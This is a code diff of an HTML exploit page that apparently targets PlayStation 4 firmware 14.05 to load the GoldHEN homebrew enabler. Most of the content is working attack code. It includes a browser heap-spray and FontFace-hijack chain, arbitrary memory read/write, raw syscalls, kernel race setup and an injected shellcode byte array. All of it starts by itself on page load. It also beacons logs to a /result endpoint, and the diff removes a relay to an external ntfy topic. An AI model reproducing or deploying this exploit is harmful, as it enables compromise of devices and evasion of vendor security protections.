@@ -12,23 +12,30 @@
 :root{color-scheme:dark;--bg:#0a0d0b;--panel:#111613;--line:#273128;--text:#eff4ed;--muted:#889288;--lime:#c8f079;--gold:#e4c96f;--mono:"Courier New",Courier,monospace;--sans:"Segoe UI",Arial,sans-serif}
 *{box-sizing:border-box}html,body{min-height:100%;margin:0;background:var(--bg);color:var(--text);font:14px/1.6 var(--sans);-webkit-font-smoothing:antialiased}
 body{min-height:100vh;background:radial-gradient(ellipse at 50% 45%,rgba(154,188,82,.10),transparent 43%),linear-gradient(135deg,#0b0f0c,#090c0a 65%,#0d100c);overflow:hidden}
-#brand{height:68px;padding:0 clamp(20px,5vw,70px);display:flex;align-items:center;gap:12px;border-bottom:1px solid rgba(255,255,255,.075);background:rgba(9,12,10,.78);font:10px var(--mono);letter-spacing:.16em;color:#aab3a9;text-transform:uppercase}
-#brand .brand-mark{width:32px;height:32px;display:grid;place-items:center;border:1px solid rgba(200,240,121,.58);border-radius:9px 3px 9px 3px;color:var(--lime);font-weight:bold;transform:rotate(-5deg)}
-#brand .brand-mark span{transform:rotate(5deg)}#brand b{color:var(--text);font-weight:600}#brand .brand-sep{margin-left:auto;color:#667066;font-size:8px}
-#wrap{max-width:980px;margin:34px auto;padding:24px;background:rgba(15,20,16,.92);border:1px solid var(--line);border-radius:9px;box-shadow:0 25px 70px rgba(0,0,0,.24)}
-#result{margin:0 0 12px;color:var(--lime);font:bold 11px/1.6 var(--mono);letter-spacing:.1em;text-transform:uppercase}
+#hdr{height:68px;padding:0 clamp(20px,5vw,70px);display:flex;align-items:center;gap:12px;border-bottom:1px solid rgba(255,255,255,.075);background:rgba(9,12,10,.78);font:10px var(--mono);letter-spacing:.16em;color:#aab3a9;text-transform:uppercase}
+#hdr b{color:var(--text);font-weight:600}#hdr span{color:#667066;font-size:8px}#hdr .st{margin-left:auto;color:var(--lime);font-size:9px}
+#bar{display:none!important}#bar i{display:none!important}
 #log{display:block;height:calc(100vh - 190px);overflow:auto;white-space:pre-wrap;overflow-wrap:anywhere;background:#090c0a;border:1px solid rgba(255,255,255,.07);border-radius:5px;padding:15px;color:#cad3c8;font:11px/1.6 var(--mono)}
-#log div{white-space:pre-wrap}
 #log .ok{color:var(--lime)}#log .bad{color:#ff8078}#log .warn{color:var(--gold)}#log .dim{color:#889288}
-#msg{display:none!important}#out{display:none!important}
-@media(max-width:600px){#brand{height:60px;padding-inline:17px;font-size:9px}#brand .brand-sep{font-size:7px}#wrap{margin:18px 12px;padding:16px}#log{height:calc(100vh - 160px);font-size:10px}}
-@media(prefers-reduced-motion:reduce){*,*::before,*::after{animation-duration:.01ms!important}}
+#foot,#b,.btn,#payload-select,#btn-log,#msg,#out{display:none!important}
 </style>
 </head>
 <body>
-<header id="brand"><span class="brand-mark" aria-hidden="true"><span>B33</span></span><span>B33 <b>GOLDHEN</b></span><span class="brand-sep">PS4 HOST / 14.05</span></header>
-<div id="wrap"><div id="result">GOLDHEN 14.05 // DIAGNOSTIC</div><div id="log"></div></div>
+<div id="hdr">
+  <b>B33 GOLDHEN</b>
+  <span id="hdr-fw">PS4 14.05</span>
+  <div id="hdr-st" class="st">READY</div>
+</div>
+<div id="wrap" style="max-width:980px;margin:34px auto;padding:24px;background:rgba(15,20,16,.92);border:1px solid #273128;border-radius:9px">
+  <div id="log"></div>
+</div>
+<div id="bar"><i id="fill"></i></div>
+<button id="b" type="button" style="display:none" aria-hidden="true">ROOT</button>
+<select id="payload-select" style="display:none" disabled><option value="goldhen" selected>GoldHEN 14.05</option></select>
+<button id="btn-hen" type="button" style="display:none" disabled>GOLDHEN</button>
+<a id="btn-log" href="/results.log" style="display:none">LOG</a>
 <div id="msg" style="display:none"></div>
+<div id="out" style="display:none"></div>
 <script>
 var __PMAP={"X1408S-IFRAME":2,"X1408S-FONT":4,"X1408S-FACE2":6,"X1408S-S1":8,"X1408S-HIT":9,"X1408S-WARM":10,"X1408S-FREED":11,"X1408S-STR":12,"X1408S-ACC":13,"X1408S-VT":14,"X1408S-VTAB":15,"X1408S-SLOTS":16,"X1408S-CANDS":17,"X1408S-FOUND":18,"X1408S-BASE64":19,"X1408S-VER":20,"X1408S-PRE":21,"X1408S-CF":22,"X1408S-PTR":23,"X1408S-PATCH1":24,"X1408S-API":25,"X1408S-TEST":26,"X1408S-GOLDFETCH":30,"X1408S-DCE-OPEN":32,"X1408S-DCE-CREATE":33,"X1408S-DCE-DELETE":34,"X1408S-START":36,"X1408S-WENTER":38,"X1408S-G-T0":40,"X1408S-WORKER-SPAWNED":42,"X1408S-WORKER-PING":44,"X1408S-WORKER-INIT":46,"X1408S-MC-ENUM":48,"X1408S-SCANSOCK":50,"X1408S-SKIP":51,"X1408S-SCAN":52,"X1408S-WORKER-D":54,"X1408S-WORKER-WALK0":55,"X1408S-WORKER-WALK1":56,"X1408S-WORKER-SETUP":57,"X1408S-WORKER-ARW":58,"X1408S-R9":59,"X1408S-G5A":60,"X1408S-SCAN4":61,"X1408S-RIG":64,"X1408S-W1-READY":66,"X1408S-INIT":67,"X1408S-RIG-WALK":68,"X1408S-RIG-ARW":69,"X1408S-W2-READY":72,"X1408S-PSPAWN-DONE":78,"X1408S-MC-FOUND":82,"X1408S-PARKSREADY":86,"X1408S-PARKS":90,"X1408S-SETUP":93,"X1408S-WIN":96,"X1408S-CHAIN":97,"X1408S-DONE":100,"X1408S-RETRY":0,"X1408S-NOWIN":0};
 var __lastP=-1;
@@ -38,7 +45,6 @@ var ctx=null, armed=false, pool=[], fam="", fired=0, mode=0, craftT=0n, craftCap
 var srcView=null;
 function swarm(){
   for(var s=11;s<=15;s++){ ctx.font=s+"px "+fam; ctx.measureText("a"); var cnt=(s===15?128:64); for(var k=0;k<cnt;k++){ var ab=new ArrayBuffer(896); if(mode===2){ var v=new DataView(ab); v.setBigUint64(192,craftT,true); v.setUint32(200,craftCap,true); v.setUint32(204,0,true);} pool.push(ab); } }
-
 }
 function installThen(proto){ Object.defineProperty(proto,"then",{configurable:true,get:function(){ fired++; if(!armed) return undefined; armed=false; try{swarm();}catch(e){plog("X1408S-SWARM-ERR",String(e));} return undefined; }}); }
 installThen(FontFace.prototype);
@@ -64,7 +70,6 @@ function run(){
     if(!hit){ plog("X1408S-S1","MISS fired="+fired); return; }
     var B=hit.base; var Bbig=B; var stale=hit.ab; var u8=new Uint8Array(stale); var dv=new DataView(stale);
     plog("X1408S-S1","B=0x"+B.toString(16)+" acc=0x"+hit.acc.toString(16));
-    try{ sessionStorage.removeItem("x1408s_s1_retry"); }catch(e){}
     var ctx1=ctx, fam1=fam;
     plog("X1408S-HIT","n="+hit.n+" poolLen="+pool.length);
     try{ var w0=ctx1.measureText("\u03A9").width; plog("X1408S-WARM","w="+w0); }catch(e){ plog("X1408S-WARMERR",String(e)); }
@@ -95,7 +100,7 @@ function run(){
     var shift=-1, vt=0n;
     for(var sh=0; sh<8; sh++){
       var val=0n;
-      for(var j2=7;j2>=0;j2--){ var bs=raw.substr((sh+j2)*2,2); if(!/^[0-9a-f]{2}$/i.test(bs)) { val=0n; break; } val=(val<<8n)|BigInt(parseInt(bs,16)); }
+      for(var j2=7;j2>=0;j2--){ val=(val<<8n)|BigInt(parseInt(raw.substr((sh+j2)*2,2),16)); }
       if((val & 7n)===0n && val>=0x800000000n && val<0x900000000n){ shift=sh; vt=val; break; }
     }
     plog("X1408S-VT","shift="+shift+" vt=0x"+vt.toString(16));
@@ -110,7 +115,7 @@ function run(){
     var vraw=memRead(vt, 96);
     plog("X1408S-VTAB","vraw="+vraw);
     var slots=[];
-    for(var si=0;si<12;si++){ var off=si*16, q=0n, invalid=false; for(var b=7;b>=0;b--){ var bs=vraw.substr(off+b*2,2); if(!/^[0-9a-f]{2}$/i.test(bs)){ invalid=true; break; } q=(q<<8n)|BigInt(parseInt(bs,16)); } slots.push(invalid?0n:q); }
+    for(var si=0;si<12;si++){ var off=si*16, q=0n; for(var b=7;b>=0;b--){ q=(q<<8n)|BigInt(parseInt(vraw.substr(off+b*2,2),16)); } slots.push(q); }
     plog("X1408S-SLOTS","s0=0x"+slots[0].toString(16)+" s1=0x"+slots[1].toString(16)+" s2=0x"+slots[2].toString(16)+" s3=0x"+slots[3].toString(16));
     dv.setUint32(4,L,true); dv.setBigUint64(8,B+20n,true);
     var textMem=0x3ad0460n, relroLo=0x3ad4000n, relroHi=0x3ad4000n+0x2233b0n;
@@ -237,12 +242,12 @@ function run(){
     }
     var readBase="";
     var cssFace=0n;
-    function pq(hex,q){ var v=0n; if(typeof hex!=="string") return v; for(var k=7;k>=0;k--){ var ss=hex.substr(q*16+k*2,2); if(!/^[0-9a-f]{2}$/i.test(ss)) return 0n; v=(v<<8n)|BigInt(parseInt(ss,16)); } return v; }
+    function pq(hex,q){ var v=0n; for(var k=7;k>=0;k--) v=(v<<8n)|BigInt(parseInt(hex.substr(q*16+k*2,2),16)); return v; }
     function isHeap(v){ return v>=0x200100000n && v<0x202000000n && (v & 7n)===0n; }
     function isMod(v){ return v>=0x800000000n && v<0x870000000n; }
     if(hitMark){
       readBase=readMem(bse,16);
-      for(var k=7;k>=0;k--){ var bs=raw.substr(64+k*2,2); if(!/^[0-9a-f]{2}$/i.test(bs)){ cssFace=0n; break; } cssFace=(cssFace<<8n)|BigInt(parseInt(bs,16)); }
+      for(var k=7;k>=0;k--) cssFace=(cssFace<<8n)|BigInt(parseInt(raw.substr(64+k*2,2),16));
       var q1=readMem(cssFace,256);
       plog("X1408S-CF","addr=0x"+cssFace.toString(16)+" d="+q1);
       var ff=0n, ffOff=-1, weakP=0n;
@@ -286,11 +291,10 @@ function run(){
         }
       }
       var winHex=readMem(hit.acc+0x20n,8);
-      var winVal=0n; for(var wk=7;wk>=0;wk--){ var bs=winHex.substr(wk*2,2); if(!/^[0-9a-f]{2}$/i.test(bs)){ winVal=0n; break; } winVal=(winVal<<8n)|BigInt(parseInt(bs,16)); }
+      var winVal=0n; for(var wk=7;wk>=0;wk--) winVal=(winVal<<8n)|BigInt(parseInt(winHex.substr(wk*2,2),16));
       plog("X1408S-WIN","acc=0x"+hit.acc.toString(16)+" id=0x"+winVal.toString(16));
       var mcl=pq(q1,11);
       var viewPtr=0n, baseAddr=0n, byteLen=0n, bufferPtr=0n, cfpFound=0n;
-      var chainCandidates=[];
       if(isHeap(mcl)){
         var mclD=readMem(mcl,128);
         var seenImpl={};
@@ -322,140 +326,15 @@ function run(){
                 if(!isHeap(vp)) continue;
                 var vd=readMem(vp,0x30);
                 var bl=pq(vd,2), ba=pq(vd,3), bp=pq(vd,4);
-                if(!isHeap(ba) || !isHeap(bp) || bl<0x1000n || bl>0x100000000n) continue;
-                var bufferHex=readMem(bp,128);
-                var foundBase=false, foundLength=false;
-                for(var xbi=0;xbi<16;xbi++){ var bv=pq(bufferHex,xbi); if(bv===ba) foundBase=true; if(bv===bl) foundLength=true; }
-                if(!foundBase || (!foundLength && bl!==0x8000n)) continue;
+                if(!isHeap(ba) || !isHeap(bp) || bl===0n) continue;
                 viewPtr=vp; baseAddr=ba; byteLen=bl; bufferPtr=bp; cfpFound=cfp;
               }
             }
           }
         }
       }
-      /* Direct q1 scan: in screenshot runs mcl is unusable while q1 already
-         exposes ArrayBufferView candidates around the recorded CF/JS pointers. */
-      if(bufferPtr===0n){
-        for(var qsi=0;qsi<32&&bufferPtr===0n;qsi++){
-          var qvp=pq(q1,qsi);
-          if(!isHeap(qvp)) continue;
-          var qvd=readMem(qvp,0x40);
-          var qLayouts=[[2,3,4],[1,2,3],[4,5,6],[3,4,5],[6,7,8]];
-          for(var qli=0;qli<qLayouts.length&&bufferPtr===0n;qli++){
-            var qbl=pq(qvd,qLayouts[qli][0]);
-            var qba=pq(qvd,qLayouts[qli][1]);
-            var qbp=pq(qvd,qLayouts[qli][2]);
-            if(!isHeap(qba)||!isHeap(qbp)||qbl<0x1000n||qbl>0x100000000n) continue;
-            var qbh=readMem(qbp,128);
-            var qfb=false,qfl=false;
-            for(var qi=0;qi<16;qi++){ var qbv=pq(qbh,qi); if(qbv===qba) qfb=true; if(qbv===qbl) qfl=true; }
-            if(qfb && (qfl || qbl===0x8000n)){
-              viewPtr=qvp;baseAddr=qba;byteLen=qbl;bufferPtr=qbp;cfpFound=qvp;
-              plog("X1408S-CHAIN-Q1","qindex="+qsi+" layout="+qli);
-            }
-          }
-        }
-      }
-      /* Screenshot recovery: mcl can be zero or miss. In real logs, CF/JS/weakP
-         point to the same object graph. Start from those concrete anchors. */
-      if(bufferPtr===0n){
-        var extraRoots=[ff,cellA,cellB,weakP,q1,cssFace,mcl,hit.acc];
-        var extraSeen={};
-        for(var er=0;er<extraRoots.length&&bufferPtr===0n;er++){
-          var eroot=extraRoots[er];
-          if(!isHeap(eroot)||extraSeen[""+eroot]) continue;
-          extraSeen[""+eroot]=1;
-          var erd=readMem(eroot,0x180);
-          for(var eo=0;eo<48&&bufferPtr===0n;eo++){
-            var ep=pq(erd,eo);
-            if(!isHeap(ep)||extraSeen[""+ep]) continue;
-            extraSeen[""+ep]=1;
-            var epd=readMem(ep,0x180);
-            for(var eo2=0;eo2<48&&bufferPtr===0n;eo2++){
-              var evp=pq(epd,eo2);
-              if(!isHeap(evp)||extraSeen[""+evp]) continue;
-              extraSeen[""+evp]=1;
-              var evd=readMem(evp,0x40);
-              var eLayouts=[[2,3,4],[1,2,3],[4,5,6],[3,4,5],[6,7,8]];
-              for(var el=0;el<eLayouts.length&&bufferPtr===0n;el++){
-                var ebl=pq(evd,eLayouts[el][0]);
-                var eba=pq(evd,eLayouts[el][1]);
-                var ebp=pq(evd,eLayouts[el][2]);
-                if(!isHeap(eba)||!isHeap(ebp)||ebl<0x1000n||ebl>0x100000000n) continue;
-                var ebh=readMem(ebp,128);
-                var efb=false, efl=false;
-                for(var ei=0;ei<16;ei++){ var ebv=pq(ebh,ei); if(ebv===eba) efb=true; if(ebv===ebl) efl=true; }
-                if(efb && (efl || ebl===0x8000n)){
-                  viewPtr=evp;baseAddr=eba;byteLen=ebl;bufferPtr=ebp;cfpFound=ep;
-                  plog("X1408S-CHAIN-SCREENSHOT","root="+eo+" layout="+el);
-                }
-              }
-            }
-          }
-        }
-      }
-      /* Deterministic fallback: scan view layouts already observed by the
-         exploit, then validate base/length/buffer consistency. */
-      if(bufferPtr===0n){
-        var chainRoots=[mcl,hit.acc,cellA,cellB,cssFace];
-        var seenChain={};
-        for(var cr=0;cr<chainRoots.length&&bufferPtr===0n;cr++){
-          var root=chainRoots[cr];
-          if(!isHeap(root)||seenChain[""+root]) continue;
-          seenChain[""+root]=1;
-          var rd=readMem(root,0x180);
-          for(var co=0;co<48&&bufferPtr===0n;co++){
-            var p1=pq(rd,co);
-            if(!isHeap(p1)||seenChain[""+p1]) continue;
-            seenChain[""+p1]=1;
-            var d1=readMem(p1,0x180);
-            for(var c1=0;c1<48&&bufferPtr===0n;c1++){
-              var p2=pq(d1,c1);
-              if(!isHeap(p2)||seenChain[""+p2]) continue;
-              seenChain[""+p2]=1;
-              var d2=readMem(p2,0x180);
-              /* View internal layout candidates: observed offsets 2/3/4
-                 and shifted 1/2/3 variants. */
-              var vpOffsets=[2,3,4,1,5,6];
-              for(var vo=0;vo<vpOffsets.length&&bufferPtr===0n;vo++){
-                var vp=pq(d2,vpOffsets[vo]);
-                if(!isHeap(vp)||seenChain[""+vp]) continue;
-                seenChain[""+vp]=1;
-                var vd=readMem(vp,0x40);
-                var layoutOffsets=[[2,3,4],[1,2,3],[4,5,6],[3,4,5],[6,7,8]];
-                for(var lo=0;lo<layoutOffsets.length&&bufferPtr===0n;lo++){
-                  var bl=pq(vd,layoutOffsets[lo][0]);
-                  var ba=pq(vd,layoutOffsets[lo][1]);
-                  var bp=pq(vd,layoutOffsets[lo][2]);
-                  if(!isHeap(ba)||!isHeap(bp)||bl<0x1000n||bl>0x100000000n) continue;
-                  var bd=readMem(bp,0x40);
-                  var baseConfirmed=false;
-                  var lengthConfirmed=false;
-                  for(var bi=0;bi<8;bi++){
-                    var bv=pq(bd,bi);
-                    if(bv===ba) baseConfirmed=true;
-                    if(bv===bl) lengthConfirmed=true;
-                  }
-                  if(baseConfirmed && (lengthConfirmed || bl===0x8000n)){
-                    var confirmedBuffer=readMem(bp,128);
-                    var confirmedBase=false, confirmedLength=false;
-                    for(var cbi=0;cbi<16;cbi++){ var cbv=pq(confirmedBuffer,cbi); if(cbv===ba) confirmedBase=true; if(cbv===bl) confirmedLength=true; }
-                    if(!confirmedBase || (!confirmedLength && bl!==0x8000n)) continue;
-                    viewPtr=vp;baseAddr=ba;byteLen=bl;bufferPtr=bp;cfpFound=p2;
-                    plog("X1408S-CHAIN-FALLBACK","layout="+lo+" baseConfirmed="+(baseConfirmed?1:0)+" lengthConfirmed="+(lengthConfirmed?1:0));
-                  }
-                }
-              }
-            }
-          }
-        }
-      }
       plog("X1408S-CHAIN","cf2=0x"+cfpFound.toString(16)+" view=0x"+viewPtr.toString(16)+" base=0x"+baseAddr.toString(16)+" len="+byteLen.toString()+" buf=0x"+bufferPtr.toString(16));
-      if(bufferPtr===0n){
-        plog("X1408S-CHAIN-NO-CANDIDATE","cf2=0");
-      }
       if(bufferPtr!==0n){
-        try{ sessionStorage.removeItem("x1408s_chain_retry"); }catch(e){}
         var bufferD=readMem(bufferPtr,128);
         plog("X1408S-BUF","d="+bufferD);
         var dataOff=-1, sizeOff=-1;
@@ -618,7 +497,7 @@ function run(){
               try{
                 plog("X1408S-WENTER","workerProbe start");
                 try{ doSys(20,0n,0n,0n,0n,0n,pg398++); ourPid=RW.read32(SCR)>>>0; plog("X1408S-G-T0","getpid rv=0x"+ourPid.toString(16)+" pg="+pg398); }catch(e){ plog("X1408S-G-T0ERR",String(e)); }
-                plog("X1408S-WORKER-SPAWN","url=/rpc_worker.js");
+                plog("X1408S-WORKER-SPAWN","url=./rpc_worker.js");
                 try{ worker398=new Worker("./rpc_worker.js?v="+Date.now()); }catch(e){ plog("X1408S-WSPAWNERR",String(e)); return; }
                 plog("X1408S-WORKER-SPAWNED","ok");
                 keep.push(worker398);
@@ -1046,20 +925,11 @@ function run(){
                   var sub1Setup=function(){ RW.write32(A1,1); RW.write16(A1+8n,0xa5a5); RW.write64(A1+0x10n,0n); RW.write64(A1+0x18n,0n); RW.write64(A1+0x20n,0n); RW.write64(A1+0x28n,0n); };
                   var sub0Orig=function(){ RW.write32(A1,0); RW.write64(A1+8n,0n); RW.write64(A1+0x10n,0n); RW.write64(A1+0x18n,0n); RW.write64(A1+0x20n,MBUF); RW.write64(A1+0x28n,0n); };
                   var parkRigs=[];
-                  /* Limit race rigs to keep PS4 browser heap stable; 18 rigs retain
-                     the socket pressure while avoiding 35 worker objects. */
-                  var parkLimit=Math.min(parkWorkers.length,18);
-                  for(var ep=0; ep<parkLimit; ep++){
+                  for(var ep=0; ep<parkWorkers.length; ep++){
                     var eb=PAD+0x1100n+BigInt(ep)*0x60n;
                     parkRigs.push({rig:parkWorkers[ep].rig, sLo:parkWorkers[ep].sLo, sHi:parkWorkers[ep].sHi, a0:eb, da:eb+0x20n, flg:eb+0x58n});
                   }
-                  plog("X1408S-PARKS","n="+parkRigs.length+" limit=18");
-                  /* Give the PS4 browser heap time to settle after 35 worker rigs;
-                     avoid continuing from a freshly saturated pool. */
-                  try{ pool=[]; }catch(e){}
-                  plog("X1408S-PARKS-GC","n="+parkRigs.length+" ms=1500");
-                  await new Promise(function(resolve){ setTimeout(resolve,1500); });
-                  plog("X1408S-POST-PARKS","gc=done step=shell-write");
+                  plog("X1408S-PARKS","n="+parkRigs.length);
                   
                   var wr64only=async function(addr,val){ await rig1.rpc("writeU32", Number(addr&0xffffffffn), Number((addr>>32n)&0xffffffffn), [Number(val&0xffffffffn), Number((val>>32n)&0xffffffffn)]); };
                   var sh=[
@@ -1081,56 +951,23 @@ function run(){
                     0x49,0xc7,0x43,0x20,0x37,0x13,0x00,0x00,
                     0x31,0xc0,
                     0xc3);
-                  plog("X1408S-POST-PARKS-SHELL","chunks="+Math.ceil(sh.length/48));
                   for(var shOff=0; shOff<sh.length; shOff+=48){
                     var shPart=sh.slice(shOff,shOff+48); while(shPart.length<48) shPart.push(0);
-                    plog("X1408S-POST-PARKS-SHELL-CHUNK","off="+shOff);
                     await wrChunk(SHELL_UC+BigInt(shOff),shPart);
-                    plog("X1408S-POST-PARKS-SHELL-CHUNK-DONE","off="+shOff);
-                    await new Promise(function(resolve){ setTimeout(resolve,100); });
                   }
                   await wrChunk(NOOP_UC,[0x31,0xc0,0xc3]);
-                  plog("X1408S-POST-PARKS-SHELL-DONE","chunks="+Math.ceil(sh.length/48));
-                  await new Promise(function(resolve){ setTimeout(resolve,500); });
-                  plog("X1408S-POST-PARKS-SOCKET-DELAY","ms=500");
                   await wr64only(P+8n,F);
                   await wr64only(F+0x18n,SHELL_UC);
                   for(var mbz=0; mbz<0x30; mbz+=8) RW.write64(MB+BigInt(mbz),0n);
                   var SADDR=RBUF+0x7d0n, logFd=-1n;
-                  plog("X1408S-POST-PARKS-SOCKET","step=before-syscalls");
                   RW.write8(SADDR,16); RW.write8(SADDR+1n,2); RW.write8(SADDR+2n,0x07); RW.write8(SADDR+3n,0xc8);
                   RW.write8(SADDR+4n,192); RW.write8(SADDR+5n,168); RW.write8(SADDR+6n,0); RW.write8(SADDR+7n,111);
                   doSys(97,2n,1n,0n,0n,0n,pg398++);
                   logFd=RW.read64(SCR);
-                  plog("X1408S-LOGSOCK-FD","fd=0x"+logFd.toString(16));
-                  if(logFd>=0n){
-                    doSys(98,logFd,SADDR,16n,0n,0n,pg398++);
-                  } else {
-                    plog("X1408S-LOGSOCK-FD-RESET","fd=-1");
-                    for(var sck=0;sck<3;sck++){
-                      doSys(97,2n,1n,0n,0n,0n,pg398++);
-                      logFd=RW.read64(SCR);
-                      plog("X1408S-LOGSOCK-FD-TRY","i="+sck+" fd=0x"+logFd.toString(16));
-                      if(logFd>=0n){ doSys(98,logFd,SADDR,16n,0n,0n,pg398++); break; }
-                    }
-                  }
+                  doSys(98,logFd,SADDR,16n,0n,0n,pg398++);
                   var rawConn=RW.read64(SCR);
                   plog("X1408S-LOGSOCK","fd=0x"+logFd.toString(16)+" rv=0x"+rawConn.toString(16));
-                  plog("X1408S-POST-PARKS-SOCKET-DONE","fd=0x"+logFd.toString(16)+" rv=0x"+rawConn.toString(16));
-                  if(logFd<0n || rawConn===0xffffffffffffffffn){
-                    plog("X1408S-LOGSOCK-RETRY","fd=0x"+logFd.toString(16)+" rv=0x"+rawConn.toString(16));
-                    try{
-                      var sockAtt=parseInt(sessionStorage.getItem("x1408s_sock_retry")||"0",10)||0;
-                      var ports=[0xc8,0xc9,0xca];
-                      var port=ports[sockAtt%ports.length];
-                      RW.write8(SADDR+2n,port); RW.write8(SADDR+3n,0xc8);
-                      plog("X1408S-LOGSOCK-PORT","attempt="+(sockAtt+1)+" port=0x"+port.toString(16));
-                      if(sockAtt<3){ sessionStorage.setItem("x1408s_sock_retry",""+(sockAtt+1)); setTimeout(function(){ location.reload(); },800); }
-                      else plog("X1408S-LOGSOCK-STOP","attempts=3");
-                    }catch(e){ plog("X1408S-LOGSOCK-RETRY-ERR",String(e)); }
-                    return;
-                  }
-                  try{ sessionStorage.removeItem("x1408s_sock_retry"); }catch(e){}
+                  
 ;
                   await wr64only(P, P+0x800n);
                   await wr64only(P+0x20n, 0x1357246800000002n);
@@ -1217,10 +1054,10 @@ function run(){
                     var delayC=0;
                     var preCalls=sprayCalls.slice(0,1);
                     var raceCalls=[];
-                    for(var dm=1; dm<18 && dm<sprayCalls.length; dm++) raceCalls.push(sprayCalls[dm]);
+                    for(var dm=1; dm<18; dm++) raceCalls.push(sprayCalls[dm]);
                     for(var sc=0; sc<0; sc++) raceCalls.push({num:41,args:[fd398]});
                     raceCalls.push({num:41,args:[fd398],save:rig2.F+0x08n});
-                    for(var sw=18; sw<115 && sw<sprayCalls.length; sw++) raceCalls.push(sprayCalls[sw]);
+                    for(var sw=18; sw<115; sw++) raceCalls.push(sprayCalls[sw]);
                     var TS=PAD+0xf00n;
                     RW.write64(TS,0n); RW.write64(TS+8n,1000000n);
                     var postCalls=[];
@@ -1880,24 +1717,23 @@ function run(){
         }
       }
     }
-  }catch(e){ plog("X1408S-ERR", String(e)+(e&&e.stack?" | "+String(e.stack):"")); }
+  }catch(e){ plog("X1408S-ERR", String(e)); }
 }
 
 var __started=false;
-function __go(){ if(__started) return; __started=true; try{ var b=document.getElementById("b"); if(b){ b.className="off"; b.disabled=true; } }catch(e){} setTimeout(run,0); }
-var __autoStart=document.getElementById("b");
-if(__autoStart) __autoStart.onclick=__go;
-setTimeout(__go, 1200);
+function __go(){ if(__started) return; __started=true; try{ var b=document.getElementById("b"); b.className="off"; b.disabled=true; }catch(e){} setTimeout(run,0); }
+document.getElementById("b").onclick=__go;
+setTimeout(__go,1200);
 
 </script>
 <script>
 (function () {
-  var logEl = document.getElementById("log") || document.getElementById("out");
-  var stEl = document.getElementById("result") || document.getElementById("hdr-st") || document.getElementById("state");
-  var barEl = null;
-  var fillEl = null;
-  var btn = null;
-  var goldBtn = null;
+  var logEl = document.getElementById("log");
+  var stEl = document.getElementById("hdr-st");
+  var barEl = document.getElementById("bar");
+  var fillEl = document.getElementById("fill");
+  var btn = document.getElementById("b");
+  var goldBtn = document.getElementById("btn-hen");
   var lines = [];
   var LOGMAX = 400;
   var origPlog = window.plog;
@@ -1928,8 +1764,8 @@ setTimeout(__go, 1200);
   var sentDone = false;
   function sendTail(reason) {
     try {
-      var txt = "GH1405 " + reason + " attempt=" + (window.__ghAttempt || 1) + "\n" + lines.join("\n") + "\n";
-      /* static host: tail beacon disabled */
+      var txt = "GHX14 " + reason + " attempt=" + (window.__ghAttempt || 1) + "\n" + lines.join("\n") + "\n";
+      if (navigator.sendBeacon) navigator.sendBeacon("/result", txt);
     } catch (e) {}
   }
   function statusFor(tag, detail) {
@@ -1977,10 +1813,16 @@ setTimeout(__go, 1200);
 
   var m = /PlayStation/.test(navigator.userAgent || "");
   setSt("READY", "");
-  addLine("GOLDHEN  PS4 14.05  //  GoldHEN v2.4b19.3", "dim");
+  addLine("GOLDHEN  B33 GOLDHEN  //  PS4 14.05  //  GoldHEN v2.419.3", "dim");
   addLine("GOLDHEN  app " + (m ? "PS4 browser" : navigator.userAgent || "browser") + "  //  attempt " + window.__ghAttempt, "dim");
-  addLine("GOLDHEN  autostart - wait, do not close or reload", "dim");
+  addLine("GOLDHEN  press ROOT to run userland + kernel + GoldHEN", "dim");
 
+  if (btn) {
+    btn.addEventListener("click", function () {
+      setSt("RUN", "run");
+      addLine("GOLDHEN  ROOT pressed - wait, do not close or reload", "warn");
+    });
+  }
   window.addEventListener("error", function (e) {
     addLine("JS-ERR  " + (e && e.message ? e.message : "error"), "bad");
     sendTail("JS-ERR");
@@ -1991,73 +1833,13 @@ setTimeout(__go, 1200);
 })();
 </script>
 <script>
-// B33 live relay for the 14.05 GoldHEN page (same ntfy topic as the B33 log page).
-(function () {
-  var topic = "https://ntfy.envs.net/b33gh-1405-logs-f978437c1aeb4847963c24a455991c86";
-  var logEl = document.getElementById("log");
-  if (!logEl) return;
-  var attempt = 1;
-  try { attempt = (parseInt(sessionStorage.getItem("x1408s_try") || "0", 10) || 0) + 1; } catch (_) {}
-  var pending = [], seq = 0, timer = null, lastFlush = 0, started = false;
-  function post(text) {
-    try { if (navigator.sendBeacon && navigator.sendBeacon(topic, text)) return true; } catch (_) {}
-    try { var x = new XMLHttpRequest(); x.open("POST", topic, true); x.send(text); return true; } catch (_) {}
-    return false;
-  }
-  function flush(why) {
-    if (timer) { clearTimeout(timer); timer = null; }
-    if (!pending.length) return;
-    var batch = pending;
-    pending = [];
-    lastFlush = Date.now();
-    var text = "[B33LOG 14.05 a=" + attempt + " n=" + (++seq) + " why=" + why + "]\n" + batch.join("\n");
-    var chunks = text.match(/[\s\S]{1,3000}/g) || [text];
-    for (var i = 0; i < chunks.length; i++)
-      post("(" + (i + 1) + "/" + chunks.length + ") " + chunks[i]);
-  }
-  function isTerminal(s) {
-    return /X1408S-(DONE|ERR|RWERR|G-T0ERR|WSPAWNERR|WORKER-ONERROR|WORKER-ERR|WORKER-INIT-FAIL|FX1|FX2|GOLDFETCHERR|ABORT|FAIL|MISS|NOMATCH|NOWIN|RETRY)|GOLDHEN \/\/ LOADED/i.test(s);
-  }
-  function onLine(text) {
-    if (!text) return;
-    pending.push(text);
-    if (pending.length > 300) pending = pending.slice(-300);
-    if (!started) { started = true; flush("start"); return; }
-    if (isTerminal(text)) { flush("terminal"); return; }
-    if (!timer) {
-      var wait = Math.max(60, 1400 - (Date.now() - lastFlush));
-      timer = setTimeout(function () { timer = null; flush("live"); }, wait);
-    }
-  }
-  function processRow(n) {
-    if (!n || n.nodeType !== 1 || n.__b33seen) return;
-    try { n.__b33seen = true; } catch (_) {}
-    onLine(String(n.textContent || ""));
-  }
-  function scan() {
-    var rows = logEl.children || [];
-    for (var i = 0; i < rows.length; i++) processRow(rows[i]);
-  }
-  if (typeof MutationObserver !== "undefined")
-    new MutationObserver(function (recs) {
-      for (var r = 0; r < recs.length; r++) {
-        var nodes = recs[r].addedNodes || [];
-        for (var k = 0; k < nodes.length; k++) processRow(nodes[k]);
-      }
-    }).observe(logEl, { childList: true });
-  else
-    setInterval(scan, 400);
-  try { scan(); } catch (_) {}
-  window.addEventListener("pagehide", function () {
-    try { scan(); } catch (_) {}
-    flush("pagehide");
-  });
-  window.addEventListener("error", function (e) {
-    try { if (e && (e.message || e.error)) onLine("JS-ERR " + String(e.message || e.error)); } catch (_) {}
-  });
-  window.addEventListener("unhandledrejection", function (e) {
